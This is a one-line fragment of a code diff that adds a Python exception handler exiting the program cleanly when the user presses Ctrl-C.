+    except KeyboardInterrupt: sys.exit()
